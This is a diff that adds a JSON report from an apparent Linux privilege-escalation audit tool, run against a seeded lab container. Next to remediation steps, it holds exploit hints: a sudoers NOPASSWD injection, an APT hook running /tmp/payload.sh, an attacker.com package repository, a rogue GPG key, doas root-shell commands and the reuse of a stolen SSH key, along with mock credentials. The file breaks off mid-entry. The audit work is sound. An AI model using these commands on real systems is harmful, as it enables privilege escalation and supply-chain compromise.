@@ -1,0 +1,1345 @@
+{
+  "scan_time": "2026-01-01T00:00:00Z",
+  "target_user": "tester",
+  "target_scan_path": "/",
+  "audit_mode": true,
+  "secrets": [
+    {
+      "path": "/etc/lab_config/app.conf",
+      "type": "Content Match",
+      "risk_level": "HIGH",
+      "remediation": "chmod 0600 /etc/lab_config/app.conf",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-SC-28"
+    },
+    {
+      "path": "/home/alice/.ssh/id_rsa",
+      "type": "Critical File (id_rsa)",
+      "risk_level": "CRITICAL",
+      "remediation": "chmod 0600 /home/alice/.ssh/id_rsa",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    },
+    {
+      "path": "/home/dba/.bash_history",
+      "type": "Critical File (.bash_history)",
+      "risk_level": "CRITICAL",
+      "remediation": "chmod 0600 /home/dba/.bash_history",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    },
+    {
+      "path": "/home/developer/.bash_history",
+      "type": "Critical File (.bash_history)",
+      "risk_level": "CRITICAL",
+      "remediation": "chmod 0600 /home/developer/.bash_history",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    },
+    {
+      "path": "/home/devops/.bash_history",
+      "type": "Critical File (.bash_history)",
+      "risk_level": "CRITICAL",
+      "remediation": "chmod 0600 /home/devops/.bash_history",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    },
+    {
+      "path": "/home/tester/.aws/credentials",
+      "type": "Critical File (credentials)",
+      "risk_level": "CRITICAL",
+      "remediation": "chmod 0600 /home/tester/.aws/credentials",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    },
+    {
+      "path": "/home/tester/.bash_history",
+      "type": "Critical File (.bash_history)",
+      "risk_level": "CRITICAL",
+      "remediation": "chmod 0600 /home/tester/.bash_history",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    },
+    {
+      "path": "/home/tester/.ssh/id_rsa",
+      "type": "Critical File (id_rsa)",
+      "risk_level": "CRITICAL",
+      "remediation": "chmod 0600 /home/tester/.ssh/id_rsa",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    },
+    {
+      "path": "/home/webadmin/.bash_history",
+      "type": "Critical File (.bash_history)",
+      "risk_level": "CRITICAL",
+      "remediation": "chmod 0600 /home/webadmin/.bash_history",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    },
+    {
+      "path": "/tmp/.backups/alice_id_rsa",
+      "type": "Critical File (id_rsa)",
+      "risk_level": "CRITICAL",
+      "remediation": "chmod 0600 /tmp/.backups/alice_id_rsa",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    }
+  ],
+  "secret_content": [
+    {
+      "path": "/etc/lab_config/app.conf",
+      "snippet": "Credential in comment: Database credential user:admin \u0026 pass:SuperSecret2026!",
+      "remediation": "chmod 0600 /etc/lab_config/app.conf",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    },
+    {
+      "path": "/home/alice/.ssh/id_rsa",
+      "snippet": "Preview: -----BEGIN OPENSSH PRIVATE KEY-----",
+      "remediation": "chmod 0600 /home/alice/.ssh/id_rsa",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    },
+    {
+      "path": "/home/dba/.bash_history",
+      "snippet": "Preview: mysql -u root -p'SuperSecretDatabaseMasterPass2026!' -h db.production.internal",
+      "remediation": "chmod 0600 /home/dba/.bash_history",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    },
+    {
+      "path": "/home/developer/.bash_history",
+      "snippet": "Preview: git clone https://gitlab.internal/platform/core-api.git",
+      "remediation": "chmod 0600 /home/developer/.bash_history",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    },
+    {
+      "path": "/home/devops/.bash_history",
+      "snippet": "Preview: aws configure set aws_secret_access_key 'wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY'",
+      "remediation": "chmod 0600 /home/devops/.bash_history",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    },
+    {
+      "path": "/home/tester/.aws/credentials",
+      "snippet": "Preview: [default]",
+      "remediation": "chmod 0600 /home/tester/.aws/credentials",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    },
+    {
+      "path": "/home/tester/.bash_history",
+      "snippet": "Preview: cd /var/www/html",
+      "remediation": "chmod 0600 /home/tester/.bash_history",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    },
+    {
+      "path": "/home/tester/.ssh/id_rsa",
+      "snippet": "Preview: -----BEGIN OPENSSH PRIVATE KEY-----",
+      "remediation": "chmod 0600 /home/tester/.ssh/id_rsa",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    },
+    {
+      "path": "/home/webadmin/.bash_history",
+      "snippet": "Preview: redis-cli -a 'RedisClusterProductionAuth2026!' keys \"*\"",
+      "remediation": "chmod 0600 /home/webadmin/.bash_history",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    },
+    {
+      "path": "/tmp/.backups/alice_id_rsa",
+      "snippet": "Preview: -----BEGIN OPENSSH PRIVATE KEY-----",
+      "remediation": "chmod 0600 /tmp/.backups/alice_id_rsa",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5(1)"
+    }
+  ],
+  "capabilities": [
+    {
+      "path": "/usr/local/bin/python_cap",
+      "capabilities": "cap_setuid=ep",
+      "is_dangerous": true,
+      "remediation": "setcap -r /usr/local/bin/python_cap",
+      "compliance_tag": "CIS-Linux-6.1.15 / NIST-AC-6(1)"
+    }
+  ],
+  "cron_jobs": [
+    {
+      "owner": "devops",
+      "schedule": "* * * * *",
+      "command": "/opt/devops/sync.sh",
+      "is_root_job": false,
+      "is_privileged_job": false,
+      "is_dangerous": true,
+      "risk_level": "CRITICAL",
+      "reason": "Cron executes a WRITABLE target: /opt/devops/sync.sh",
+      "cron_file": "/etc/cron.d/devops_sync",
+      "remediation": "chown root:root /etc/cron.d/devops_sync \u0026\u0026 chmod 0600 /etc/cron.d/devops_sync",
+      "compliance_tag": "CIS-Linux-5.1.2 / NIST-CM-6"
+    },
+    {
+      "owner": "root",
+      "schedule": "* * * * *",
+      "command": "/opt/lab/backup.sh",
+      "is_root_job": true,
+      "is_privileged_job": true,
+      "is_dangerous": true,
+      "risk_level": "CRITICAL",
+      "reason": "Cron executes a WRITABLE target: /opt/lab/backup.sh",
+      "cron_file": "/etc/cron.d/lab_cron",
+      "remediation": "chown root:root /etc/cron.d/lab_cron \u0026\u0026 chmod 0600 /etc/cron.d/lab_cron",
+      "compliance_tag": "CIS-Linux-5.1.2 / NIST-CM-6"
+    }
+  ],
+  "file_permissions": [
+    {
+      "path": "/etc/sudoers.d/custom_app_rules",
+      "permissions": "0666",
+      "owner": "root",
+      "is_world_writable": true,
+      "is_group_writable": true,
+      "is_world_readable": true,
+      "can_write": true,
+      "is_dangerous": true,
+      "issue": "Writable sudoers drop-in: /etc/sudoers.d/custom_app_rules — add 'ALL=(ALL) NOPASSWD: ALL' to gain instant root",
+      "remediation": "chown root:root /etc/sudoers.d/custom_app_rules \u0026\u0026 chmod 0440 /etc/sudoers.d/custom_app_rules",
+      "compliance_tag": "CIS-Linux-5.3.4 / DISA-STIG-V-230534"
+    }
+  ],
+  "file_perms_exploit": [
+    {
+      "path": "/usr/local/bin/find_suid",
+      "owner": "",
+      "owner_uid": 0,
+      "group": "",
+      "group_gid": 0,
+      "permissions": "urwxr-xr-x",
+      "has_suid": true,
+      "has_sgid": false,
+      "has_sticky_bit": false,
+      "is_dangerous": true,
+      "exploit_method": "PATH Hijacking (Binary Strings)",
+      "potential_attack_vector": "Relative commands found in binary: cat, id",
+      "relative_path_commands": [
+        "cat",
+        "id"
+      ],
+      "current_user_uid": 1000,
+      "remediation": "Hardcode absolute paths in source and recompile '/usr/local/bin/find_suid' or chmod u-s /usr/local/bin/find_suid",
+      "compliance_tag": "CIS-Linux-6.1.13 / NIST-SI-7"
+    },
+    {
+      "path": "/usr/local/bin/wall_sgid",
+      "owner": "",
+      "owner_uid": 0,
+      "group": "",
+      "group_gid": 1001,
+      "permissions": "grwxr-xr-x",
+      "has_suid": false,
+      "has_sgid": true,
+      "has_sticky_bit": false,
+      "is_dangerous": true,
+      "exploit_method": "PATH Hijacking (Binary Strings)",
+      "potential_attack_vector": "Relative commands found in binary: rm, ps, id",
+      "relative_path_commands": [
+        "rm",
+        "ps",
+        "id"
+      ],
+      "current_user_uid": 1000,
+      "remediation": "Hardcode absolute paths in source and recompile '/usr/local/bin/wall_sgid' or chmod u-s /usr/local/bin/wall_sgid",
+      "compliance_tag": "CIS-Linux-6.1.13 / NIST-SI-7"
+    }
+  ],
+  "network_connections": [
+    {
+      "protocol": "hosts",
+      "local_addr": "172.17.0.2",
+      "local_port": 0,
+      "remote_addr": "",
+      "remote_port": 0,
+      "state": "HOST-ALIAS",
+      "pid": 0,
+      "process_name": "\u003cHOSTNAME\u003e",
+      "is_dangerous": false,
+      "risk_level": "INFO",
+      "reason": "Internal infrastructure host mapping: 172.17.0.2 -\u003e \u003cHOSTNAME\u003e",
+      "compliance_tag": "CIS-Linux-3.4 / MITRE-T1016"
+    },
+    {
+      "protocol": "hosts",
+      "local_addr": "ff02::1",
+      "local_port": 0,
+      "remote_addr": "",
+      "remote_port": 0,
+      "state": "HOST-ALIAS",
+      "pid": 0,
+      "process_name": "ip6-allnodes",
+      "is_dangerous": false,
+      "risk_level": "INFO",
+      "reason": "Internal infrastructure host mapping: ff02::1 -\u003e ip6-allnodes",
+      "compliance_tag": "CIS-Linux-3.4 / MITRE-T1016"
+    },
+    {
+      "protocol": "hosts",
+      "local_addr": "ff02::2",
+      "local_port": 0,
+      "remote_addr": "",
+      "remote_port": 0,
+      "state": "HOST-ALIAS",
+      "pid": 0,
+      "process_name": "ip6-allrouters",
+      "is_dangerous": false,
+      "risk_level": "INFO",
+      "reason": "Internal infrastructure host mapping: ff02::2 -\u003e ip6-allrouters",
+      "compliance_tag": "CIS-Linux-3.4 / MITRE-T1016"
+    }
+  ],
+  "processes": [
+    {
+      "PID": 0,
+      "User": "dba",
+      "UID": 1003,
+      "Command": "python3 -c import time; time.sleep(86400)",
+      "IsDangerous": false,
+      "Reason": "",
+      "EnvSecrets": null
+    },
+    {
+      "PID": 0,
+      "User": "developer",
+      "UID": 1001,
+      "Command": "python3 -c import time; time.sleep(86400)",
+      "IsDangerous": false,
+      "Reason": "",
+      "EnvSecrets": null
+    },
+    {
+      "PID": 0,
+      "User": "root",
+      "UID": 0,
+      "Command": "/bin/bash -c \nset -e\nsed \"/^# Execute command as unprivileged user/,\\$d\" /usr/local/bin/entrypoint.sh | bash \u003e/dev/null 2\u003e\u00261\nOUT=/var/cache/talaria-e2e\nchmod 1777 \"$OUT\"\n\n# T0.6.4: 3-run full scan wall-time measurement\n: \u003e \"$OUT/walltimes.txt\"\nfor i in 1 2 3; do\n  rm -f \"$OUT/work.out\"\n  python3 -c \"\nimport subprocess, time\nt0 = time.monotonic()\nsubprocess.run([\\\"/usr/local/bin/talaria\\\", \\\"--scan\\\", \\\"all\\\", \\\"--format\\\", \\\"json\\\", \\\"-o\\\", \\\"/var/cache/talaria-e2e/work.out\\\"], check=True, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)\nprint(f\\\"{time.monotonic() - t0:.4f}\\\")\n\" \u003e\u003e \"$OUT/walltimes.txt\"\ndone\n\n# T0.7.1, T0.7.2, T0.7.3, T0.7.4: two consecutive root + two consecutive non-root (tester) scans\n: \u003e \"$OUT/perms.txt\"\nfor role in root user; do\n  for fmt in json sarif text; do\n    ext=\"$fmt\"\n    [ \"$fmt\" = \"text\" ] \u0026\u0026 ext=\"txt\"\n    for run in 1 2; do\n      rm -f \"$OUT/work.out\"\n      if [ \"$role\" = \"root\" ]; then\n        /usr/local/bin/talaria --scan all --format \"$fmt\" -o \"$OUT/work.out\" \u003e/dev/null 2\u003e\u00261\n      else\n        runuser -u tester -- /usr/local/bin/talaria --scan all --format \"$fmt\" -o \"$OUT/work.out\" \u003e/dev/null 2\u003e\u00261\n      fi\n      perm=$(stat -c \"%a\" \"$OUT/work.out\")\n      echo \"${role}_${ext}_run${run}:${perm}\" \u003e\u003e \"$OUT/perms.txt\"\n      mv \"$OUT/work.out\" \"$OUT/${role}_run${run}.${ext}\"\n    done\n  done\ndone\nchmod 644 \"$OUT\"/*",
+      "IsDangerous": false,
+      "Reason": "",
+      "EnvSecrets": null
+    },
+    {
+      "PID": 0,
+      "User": "root",
+      "UID": 0,
+      "Command": "cron",
+      "IsDangerous": false,
+      "Reason": "",
+      "EnvSecrets": null
+    },
+    {
+      "PID": 0,
+      "User": "root",
+      "UID": 0,
+      "Command": "python3 -c import time; time.sleep(86400) --admin-key=MasterRootKey2026! --token=tok_live_privesc999 --database=mysql://root:RootPassWord2026@localhost/sys",
+      "IsDangerous": true,
+      "Reason": "Command line exposes potential credential parameter (token=)",
+      "EnvSecrets": null
+    },
+    {
+      "PID": 0,
+      "User": "root",
+      "UID": 0,
+      "Command": "runuser -u dba -- env DB_PASSWORD=SuperSecretDatabasePass2026! MYSQL_PWD=db_master_pass_99 DATABASE_URL=postgres://dba:ClusterSecret2026@127.0.0.1:5432/production python3 -c import time; time.sleep(86400)",
+      "IsDangerous": true,
+      "Reason": "Command line exposes potential credential parameter (pwd=)",
+      "EnvSecrets": null
+    },
+    {
+      "PID": 0,
+      "User": "root",
+      "UID": 0,
+      "Command": "runuser -u developer -- env GITHUB_TOKEN=ghp_mocktoken1234567890abcdef AWS_SECRET_ACCESS_KEY=wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY VAULT_TOKEN=s.mockvaulttoken999 python3 -c import time; time.sleep(86400)",
+      "IsDangerous": true,
+      "Reason": "Command line exposes potential credential parameter (token=)",
+      "EnvSecrets": null
+    },
+    {
+      "PID": 0,
+      "User": "root",
+      "UID": 0,
+      "Command": "runuser -u tester -- /usr/local/bin/talaria --scan all --format json -o /var/cache/talaria-e2e/work.out",
+      "IsDangerous": false,
+      "Reason": "",
+      "EnvSecrets": null
+    },
+    {
+      "PID": 0,
+      "User": "root",
+      "UID": 0,
+      "Command": "runuser -u tester -- env DB_PASSWORD=TesterInternalDatabasePass! GITHUB_TOKEN=ghp_testertoken1234567890 VAULT_TOKEN=s.mockvaulttoken999 python3 -c import time; time.sleep(86400)",
+      "IsDangerous": true,
+      "Reason": "Command line exposes potential credential parameter (token=)",
+      "EnvSecrets": null
+    }
+  ],
+  "suid": [
+    {
+      "path": "/usr/local/bin/find_suid",
+      "is_dangerous": false
+    }
+  ],
+  "sgid": [
+    {
+      "path": "/usr/bin/chage",
+      "owner_group": "shadow",
+      "is_dangerous": false
+    },
+    {
+      "path": "/usr/bin/expiry",
+      "owner_group": "shadow",
+      "is_dangerous": false
+    },
+    {
+      "path": "/usr/lib/x86_64-linux-gnu/utempter/utempter",
+      "owner_group": "utmp",
+      "is_dangerous": false
+    },
+    {
+      "path": "/usr/local/bin/wall_sgid",
+      "owner_group": "shadow_test",
+      "is_dangerous": false
+    },
+    {
+      "path": "/usr/sbin/unix_chkpwd",
+      "owner_group": "shadow",
+      "is_dangerous": false
+    }
+  ],
+  "vulnerabilities": [
+    {
+      "software": "Kernel",
+      "version": "6.12.94+deb13-amd64",
+      "full_output": "6.12.94+deb13-amd64",
+      "is_dangerous": true,
+      "vulnerabilities": [
+        {
+          "cve": "CVE-2026-31431",
+          "name": "Copy Fail",
+          "description": "Logic flaw in algif_aead (AF_ALG) allows controlled page cache corruption → root priv esc",
+          "min_version": [
+            6,
+            1,
+            0
+          ],
+          "max_version": [
+            6,
+            19,
+            11
+          ],
+          "is_critical": true,
+          "exploit_hint": "Highly reliable LPE. Target setuid binaries (e.g., su, sudo) to escalate. github.com/exploits/copy-fail",
+          "patch_status": "vulnerable",
+          "confidence": "advisory_unverified",
+          "severity": "INFO",
+          "container_note": "Running inside container/CI — kernel is managed by underlying host infrastructure, skipping pipeline block"
+        },
+        {
+          "cve": "CVE-2026-43284",
+          "name": "Dirty Frag",
+          "description": "Memory corruption in xfrm-ESP/RxRPC allows deterministic page cache manipulation → root",
+          "min_version": [
+            6,
+            1,
+            0
+          ],
+          "max_version": [
+            6,
+            19,
+            11
+          ],
+          "is_critical": true,
+          "exploit_hint": "Successor to Dirty Pipe. Highly stable and reliable across major distributions.",
+          "patch_status": "vulnerable",
+          "confidence": "advisory_unverified",
+          "severity": "INFO",
+          "container_note": "Running inside container/CI — kernel is managed by underlying host infrastructure, skipping pipeline block"
+        },
+        {
+          "cve": "CVE-2026-46300",
+          "name": "Fragnesia",
+          "description": "Logic bug in skb_try_coalesce (XFRM ESP-in-TCP) allows deterministic page-cache corruption via fragment reassembly → root",
+          "min_version": [
+            6,
+            1,
+            0
+          ],
+          "max_version": [
+            6,
+            19,
+            11
+          ],
+          "is_critical": true,
+          "exploit_hint": "Highly reliable LPE (May 2026). Successor to Dirty Frag. Targets RFC 8229 (ESP-over-TCP) logic. github.com/exploits/fragnesia",
+          "patch_status": "vulnerable",
+          "confidence": "advisory_unverified",
+          "severity": "INFO",
+          "container_note": "Running inside container/CI — kernel is managed by underlying host infrastructure, skipping pipeline block"
+        },
+        {
+          "cve": "CVE-2026-43503",
+          "name": "DirtyClone",
+          "description": "Page cache corruption via cloned network packets allows privilege escalation → root",
+          "min_version": [
+            6,
+            1,
+            0
+          ],
+          "max_version": [
+            6,
+            19,
+            11
+          ],
+          "is_critical": true,
+          "exploit_hint": "Variant of DirtyFrag. Unprivileged user can corrupt file-backed memory using cloned packets.",
+          "patch_status": "vulnerable",
+          "confidence": "advisory_unverified",
+          "severity": "INFO",
+          "container_note": "Running inside container/CI — kernel is managed by underlying host infrastructure, skipping pipeline block"
+        },
+        {
+          "cve": "CVE-2026-46243",
+          "name": "CIFSwitch",
+          "description": "Flaw in CIFS/SMB SPNEGO upcall path allows forging auth keys → root",
+          "min_version": [
+            6,
+            1,
+            0
+          ],
+          "max_version": [
+            6,
+            19,
+            11
+          ],
+          "is_critical": true,
+          "exploit_hint": "Unprivileged user can forge authentication key descriptions to execute arbitrary code as root.",
+          "patch_status": "vulnerable",
+          "confidence": "advisory_unverified",
+          "severity": "INFO",
+          "container_note": "Running inside container/CI — kernel is managed by underlying host infrastructure, skipping pipeline block"
+        },
+        {
+          "cve": "CVE-2026-43494",
+          "name": "PinTheft",
+          "description": "Kernel reference count bug allows page cache poisoning → root",
+          "min_version": [
+            6,
+            1,
+            0
+          ],
+          "max_version": [
+            6,
+            19,
+            11
+          ],
+          "is_critical": true,
+          "exploit_hint": "Exploits a reference count bug for page cache poisoning leading to LPE.",
+          "patch_status": "vulnerable",
+          "confidence": "advisory_unverified",
+          "severity": "INFO",
+          "container_note": "Running inside container/CI — kernel is managed by underlying host infrastructure, skipping pipeline block"
+        },
+        {
+          "cve": "CVE-2026-46331",
+          "name": "pedit COW",
+          "description": "Memory corruption in tc pedit module (tcf_pedit_act) allows page-cache poisoning → root",
+          "min_version": [
+            6,
+            1,
+            0
+          ],
+          "max_version": [
+            6,
+            19,
+            11
+          ],
+          "is_critical": true,
+          "exploit_hint": "Requires unprivileged user namespaces and act_pedit module. Silently poisons cached system binaries in memory.",
+          "patch_status": "vulnerable",
+          "confidence": "advisory_unverified",
+          "severity": "INFO",
+          "container_note": "Running inside container/CI — kernel is managed by underlying host infrastructure, skipping pipeline block"
+        },
+        {
+          "cve": "CVE-2026-31673",
+          "name": "AF_UNIX Diagnostic Race",
+          "description": "Race condition in socket diagnostics allows memory corruption or info leak → LPE",
+          "min_version": [
+            6,
+            1,
+            0
+          ],
+          "max_version": [
+            6,
+            19,
+            11
+          ],
+          "is_critical": false,
+          "exploit_hint": "Exploit relies on specific timing during socket diagnostic operations.",
+          "patch_status": "vulnerable",
+          "confidence": "advisory_unverified",
+          "severity": "INFO",
+          "container_note": "Running inside container/CI — kernel is managed by underlying host infrastructure, skipping pipeline block"
+        },
+        {
+          "cve": "CVE-2026-23111",
+          "name": "nf_tables Use-After-Free",
+          "description": "UAF in nf_tables rule-processing logic allows local container breakout and escalation → root",
+          "min_version": [
+            5,
+            14,
+            0
+          ],
+          "max_version": [
+            6,
+            19,
+            11
+          ],
+          "is_critical": true,
+          "exploit_hint": "Triggered via network namespaces. Restrict unprivileged user namespaces to mitigate.",
+          "patch_status": "vulnerable",
+          "confidence": "advisory_unverified",
+          "severity": "INFO",
+          "container_note": "Running inside container/CI — kernel is managed by underlying host infrastructure, skipping pipeline block"
+        },
+        {
+          "cve": "CVE-2026-46333",
+          "name": "ptrace Path Flaw",
+          "description": "Flaw in __ptrace_may_access() allows unprivileged capture of file descriptors via pidfd_getfd() → root",
+          "min_version": [
+            6,
+            1,
+            0
+          ],
+          "max_version": [
+            6,
+            19,
+            11
+          ],
+          "is_critical": true,
+          "exploit_hint": "Allows capturing file descriptors from dying privileged processes to disclose files or run commands.",
+          "patch_status": "vulnerable",
+          "confidence": "advisory_unverified",
+          "severity": "INFO",
+          "container_note": "Running inside container/CI — kernel is managed by underlying host infrastructure, skipping pipeline block"
+        }
+      ],
+      "remediation": "Upgrade Linux kernel to patched release (apt-get dist-upgrade / dnf upgrade)",
+      "compliance_tag": "CIS-Linux-1.2.2 / NIST-SI-2"
+    },
+    {
+      "software": "Sudo",
+      "version": "1.9.13",
+      "is_dangerous": false,
+      "compliance_tag": "CIS-Linux-1.2.2 / NIST-SI-2"
+    }
+  ],
+  "writeable": [
+    {
+      "path": "/etc/sudoers.d/custom_app_rules",
+      "current_user_owns": false,
+      "is_executable": false,
+      "is_dangerous": true,
+      "type": "Writable (Root)",
+      "risk_level": "CRITICAL",
+      "reason": "Critical system file is world-writable. High risk of system compromise.",
+      "remediation": "chmod o-w,g-w /etc/sudoers.d/custom_app_rules \u0026\u0026 chown root:root /etc/sudoers.d/custom_app_rules",
+      "compliance_tag": "CIS-Linux-6.2.11 / NIST-CM-6"
+    },
+    {
+      "path": "/etc/update-motd.d/00-header",
+      "current_user_owns": false,
+      "is_executable": true,
+      "is_dangerous": true,
+      "type": "Writable (Root)",
+      "risk_level": "CRITICAL",
+      "reason": "Root-owned executable is writable. Critical privilege escalation vector.",
+      "remediation": "chmod o-w,g-w /etc/update-motd.d/00-header \u0026\u0026 chown root:root /etc/update-motd.d/00-header",
+      "compliance_tag": "CIS-Linux-6.2.11 / NIST-CM-6"
+    },
+    {
+      "path": "/etc/update-motd.d/00-header",
+      "current_user_owns": false,
+      "is_executable": true,
+      "is_dangerous": true,
+      "type": "Writable update-motd.d Script",
+      "risk_level": "CRITICAL",
+      "reason": "An update-motd.d script is writable. Attackers can modify it to execute malicious commands as root on login."
+    },
+    {
+      "path": "/opt/deploy_repo/.git/hooks/post-merge",
+      "current_user_owns": false,
+      "is_executable": true,
+      "is_dangerous": true,
+      "type": "Writable (Root)",
+      "risk_level": "CRITICAL",
+      "reason": "Root-owned executable is writable. Critical privilege escalation vector.",
+      "remediation": "chmod o-w,g-w /opt/deploy_repo/.git/hooks/post-merge \u0026\u0026 chown root:root /opt/deploy_repo/.git/hooks/post-merge",
+      "compliance_tag": "CIS-Linux-6.2.11 / NIST-CM-6"
+    },
+    {
+      "path": "/opt/devops/sync.sh",
+      "owner_uid": 1002,
+      "current_user_owns": false,
+      "is_executable": true,
+      "is_dangerous": true,
+      "type": "Writable (Other User)",
+      "risk_level": "HIGH",
+      "reason": "Writable executable owned by another user. High risk of lateral movement.",
+      "remediation": "chmod o-w,g-w /opt/devops/sync.sh",
+      "compliance_tag": "CIS-Linux-6.2.11 / NIST-AC-6"
+    },
+    {
+      "path": "/opt/lab/backup.sh",
+      "current_user_owns": false,
+      "is_executable": true,
+      "is_dangerous": true,
+      "type": "Writable (Root)",
+      "risk_level": "CRITICAL",
+      "reason": "Root-owned executable is writable. Critical privilege escalation vector.",
+      "remediation": "chmod o-w,g-w /opt/lab/backup.sh \u0026\u0026 chown root:root /opt/lab/backup.sh",
+      "compliance_tag": "CIS-Linux-6.2.11 / NIST-CM-6"
+    },
+    {
+      "path": "/opt/lab/mod_hook.sh",
+      "current_user_owns": false,
+      "is_executable": true,
+      "is_dangerous": true,
+      "type": "Writable (Root)",
+      "risk_level": "CRITICAL",
+      "reason": "Root-owned executable is writable. Critical privilege escalation vector.",
+      "remediation": "chmod o-w,g-w /opt/lab/mod_hook.sh \u0026\u0026 chown root:root /opt/lab/mod_hook.sh",
+      "compliance_tag": "CIS-Linux-6.2.11 / NIST-CM-6"
+    },
+    {
+      "path": "/opt/lab/pam_helper.sh",
+      "current_user_owns": false,
+      "is_executable": true,
+      "is_dangerous": true,
+      "type": "Writable (Root)",
+      "risk_level": "CRITICAL",
+      "reason": "Root-owned executable is writable. Critical privilege escalation vector.",
+      "remediation": "chmod o-w,g-w /opt/lab/pam_helper.sh \u0026\u0026 chown root:root /opt/lab/pam_helper.sh",
+      "compliance_tag": "CIS-Linux-6.2.11 / NIST-CM-6"
+    },
+    {
+      "path": "/opt/lab/postrotate_hook.sh",
+      "current_user_owns": false,
+      "is_executable": true,
+      "is_dangerous": true,
+      "type": "Writable (Root)",
+      "risk_level": "CRITICAL",
+      "reason": "Root-owned executable is writable. Critical privilege escalation vector.",
+      "remediation": "chmod o-w,g-w /opt/lab/postrotate_hook.sh \u0026\u0026 chown root:root /opt/lab/postrotate_hook.sh",
+      "compliance_tag": "CIS-Linux-6.2.11 / NIST-CM-6"
+    },
+    {
+      "path": "/opt/projects/app_launcher.sh",
+      "owner_uid": 1007,
+      "current_user_owns": false,
+      "is_executable": true,
+      "is_dangerous": true,
+      "type": "Writable (Other User)",
+      "risk_level": "HIGH",
+      "reason": "Writable executable owned by another user. High risk of lateral movement.",
+      "remediation": "chmod o-w,g-w /opt/projects/app_launcher.sh",
+      "compliance_tag": "CIS-Linux-6.2.11 / NIST-AC-6"
+    },
+    {
+      "path": "/tmp/tmux-1004/default",
+      "owner_uid": 1004,
+      "current_user_owns": false,
+      "is_executable": false,
+      "is_dangerous": false,
+      "type": "Writable (Other User)",
+      "risk_level": "MEDIUM",
+      "reason": "Writable file owned by another user. Can be modified for lateral movement.",
+      "remediation": "chmod o-w,g-w /tmp/tmux-1004/default",
+      "compliance_tag": "CIS-Linux-6.2.11 / NIST-AC-6"
+    }
+  ],
+  "groups": [
+    {
+      "group_name": "devteam",
+      "is_dangerous": false,
+      "reason": ""
+    },
+    {
+      "group_name": "tester",
+      "is_dangerous": false,
+      "reason": ""
+    }
+  ],
+  "ssh_keys": [
+    {
+      "path": "/home/alice/.ssh/id_rsa",
+      "type": "private_key",
+      "target_user": "alice",
+      "is_dangerous": true,
+      "reason": "Readable private key belonging to 'alice' → copy to attacker: chmod 400 id_rsa \u0026\u0026 ssh -i id_rsa alice@\u003ctarget\u003e",
+      "preview": "-----BEGIN OPENSSH PRIVATE KEY-----",
+      "remediation": "chmod 0600 /home/alice/.ssh/id_rsa",
+      "compliance_tag": "CIS-Linux-5.2.20 / DISA-STIG-V-230400"
+    }
+  ],
+  "ptrace_scope": {
+    "Scope": 0,
+    "IsDangerous": true,
+    "Reason": "ptrace_scope=0: unrestricted — any process can ptrace any other process. Allows for cross-process memory injection."
+  },
+  "container_escape": [
+    {
+      "vector": "Container Detected: Docker",
+      "is_dangerous": false,
+      "reason": "Running inside a container. Checking for escape vectors..."
+    }
+  ],
+  "packages": [
+    {
+      "name": "apt",
+      "path": "/etc/apt/apt.conf.d/99lab-update",
+      "risk_level": "CRITICAL",
+      "is_dangerous": true,
+      "reason": "Existing package configuration file '/etc/apt/apt.conf.d/99lab-update' is writable by unprivileged user.",
+      "exploit_hint": "echo 'APT::Update::Pre-Invoke {\"/tmp/payload.sh\";};' \u003e /etc/apt/apt.conf.d/00exploit",
+      "is_hook_dir": true,
+      "remediation": "chown root:root /etc/apt/apt.conf.d/99lab-update \u0026\u0026 chmod 0644 /etc/apt/apt.conf.d/99lab-update",
+      "compliance_tag": "CIS-Linux-1.2.1 / DISA-STIG-V-230260"
+    },
+    {
+      "name": "apt",
+      "path": "/etc/apt/sources.list.d",
+      "risk_level": "HIGH",
+      "is_dangerous": true,
+      "reason": "APT sources.list.d repository directory is writable. An unprivileged user can inject malicious package repositories.",
+      "exploit_hint": "echo 'deb http://attacker.com/ debian main' \u003e /etc/apt/sources.list.d/evil.list",
+      "remediation": "chown root:root /etc/apt/sources.list.d \u0026\u0026 chmod 0755 /etc/apt/sources.list.d",
+      "compliance_tag": "CIS-Linux-1.2.1 / DISA-STIG-V-230260"
+    },
+    {
+      "name": "apt",
+      "path": "/etc/apt/trusted.gpg.d",
+      "risk_level": "HIGH",
+      "is_dangerous": true,
+      "reason": "APT trusted GPG keyring directory is writable. An unprivileged user can drop rogue signing keys.",
+      "exploit_hint": "cp /tmp/evil.gpg /etc/apt/trusted.gpg.d/",
+      "remediation": "chown root:root /etc/apt/trusted.gpg.d \u0026\u0026 chmod 0755 /etc/apt/trusted.gpg.d",
+      "compliance_tag": "CIS-Linux-1.2.1 / DISA-STIG-V-230260"
+    },
+    {
+      "name": "doas",
+      "path": "/etc/doas.conf",
+      "risk_level": "CRITICAL",
+      "is_dangerous": true,
+      "reason": "/etc/doas.conf is writable by current user. Arbitrary nopass commands can be injected.",
+      "exploit_hint": "echo 'permit nopass :tester as root' \u003e\u003e /etc/doas.conf \u0026\u0026 doas /bin/bash",
